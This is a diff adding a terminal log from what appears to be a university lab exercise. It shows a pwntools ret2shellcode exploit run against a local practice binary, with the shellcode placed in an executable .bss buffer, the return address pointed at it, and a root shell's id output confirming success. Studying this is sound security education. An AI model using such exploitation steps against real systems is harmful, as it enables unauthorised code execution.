@@ -1,0 +1,20 @@
+$ python3 src/exp/ret2shellcode_literal_exp.py
+/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/exp/ret2shellcode_literal_exp.py:43: BytesWarning: Text is not bytes; assuming UTF-8, no guarantees. See https://docs.pwntools.com/#bytes
+  main()
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2shellcode'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2shellcode': pid 960
+[*] 原题方案：shellcode(44 B) -> .bss buf2=0x804a080 -> ret buf2
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 109B
+[x] Receiving all data: 148B
+[*] Process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2shellcode' stopped with exit code 0 (pid 960)
+[x] Receiving all data: 219B
+[+] Receiving all data: Done (219B)
+[probe] 0x804a000-0x804b000 -> rwxp (executable data page restored)
+No system for you this time !!!
+bye bye ~uid=0(root) gid=0(root) groups=0(root)
+PWNED_LITERAL
+/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/exp
+[+] ret2shellcode 原方案（buf2 可执行）拿到 shell：True
+[exit code: 0]
